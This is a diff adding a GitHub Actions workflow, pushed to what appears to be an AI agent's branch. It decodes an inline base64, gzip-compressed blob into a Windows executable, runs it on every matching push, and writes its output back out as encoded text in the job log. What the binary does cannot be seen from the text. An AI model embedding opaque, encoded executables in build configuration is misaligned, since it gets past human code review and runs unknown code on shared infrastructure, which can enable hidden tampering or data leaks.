@@ -1,0 +1,37 @@
+name: probe-com
+on:
+  push:
+    branches: [claude/project-thread-7t22ef]
+    paths: ['.github/workflows/probe-com.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: crtwfirst
+        if: always()
+        shell: bash
+        run: |
+          base64 -d <<'B64' | gunzip > crtwfirst.exe
+          H4sIAAiiLmsC/+1WTWwbRRR+61rFdeRgVZhDVZpdKXAoxZpZFFGqRrIhTlzVKBv/pC2pmm7tTexgr8N63ISCkCvXopuQCwdUJASKwgHBJVIR1C1CQUUuQalA
+          IFFQxF8umPZaInFhmdn12oaQ0mMl8qTZ+d5733v75u3Ozj7z7DRwAOCEv0sA/lum6ejsutwJH+y4LlziIteFeDpT4Ce1/Lgm5/ikrKp5wp9SeK2o8hmV7xuM
+          8bl8SvF3A0ghgAjnhIWbDz1v5/sZHFwH12kVYxfkbQy7KoYdANsbFnsGqRWzDQIVk+htJPC2UtlS5wEO3mlxAWt9K5S3G+5ewgJA9x38fqJMEzpPOhoFOTc2
+          n97ypF9LyUQGuMlZBrZmcG0oMeC3aOBiOdCmS1nya0o2n7TWZD5cls+9gfcUbMn/Soalid8NX0QIwAKgAOBlfU13D0Undqbf5QMgGb44daV1itMX6MXwSVSf
+          7TnJrAFm+Lb8mTP9qo3mjzM3zLoqy0QoLzlLT8aK3tILzr6ie+xa0KUqtaB7atZFPZXl4lr1DI27DPRSf53WUj3G1E6mvsLUHFP3MJW9tVYRbzeLqJaZ28/c
+          x5g7YnpYYbSOarLpZLu8eoUhtn0m9hq+MOVI15zmNsVL4dJLHAdzAa64rq9NQFQaMnpYK6ylH70aOzKsfxk1fCkrs16b6Tq3Ou+kDLJvoNfYBlB013+kqUzb
+          XJjTPQycv+Ci15mugXOr+ufFG7cc+qdn/zDZHfVFyp41WXNBboHNtbOM3VtZJwfu/2jPWGWVJMo1h529tEl2SqUsyqZ3+ObWwzZ9aAO9VmL0x1gRFz2f/GkY
+          RrOW7mYt599gpKAVMfPWCm1Zf/HGidGR36wXZb6VCdq6d2kHM7D+3cbr+i/DQ1KaUdqbqPewUNq8E1dXtuSekhgE4TCEYBBi9HnamgQJiLfpfXAIom16hM5x
+          OlNL8HBISsR7J4vExJFgPGQqYxmtQPwMZWWiaP6WLZXRlKSt5AsNPwUsvu9QtDefTZl4MNZMCUmNTJkRB/gCkTXicbebFDXlsQ4z+3/C+4/vXLfQwl8L1jm9
+          v832E8XHhX//Rmap/QwdM3S80+As0vljOmrC3XMAQtMZImn5pFIoUG1AITGSCstqKqswb0whIfV0RsurOUUlw7KWkU9llSD1HNEyROnPmLRRxeKwiFHaVaoy
+          NDWuWPA5RVOV7OOiP5XNQq5wmrbJhJuI1/on2I460C4koEfQowijJ9BB1I8k9DIqozn0GnoTzaP30SL6EF1BS+gL9BX6Dv2AfkW30YN4N96L9+MITuAR/CIu
+          Yx2/hy/iKv4er+E6vk/0iA+Iu8R9oig+LSbEEVEWx8Wtc/dekb8A6QFx8wAMAAA=
+          B64
+          set +e
+          timeout 60 ./crtwfirst.exe < /dev/null > crtwfirst.txt
+          echo "exit=$?"
+          sha256sum crtwfirst.txt
+          echo BEGIN-crtwfirst
+          gzip -9c crtwfirst.txt | base64 -w 4000
+          echo END-crtwfirst
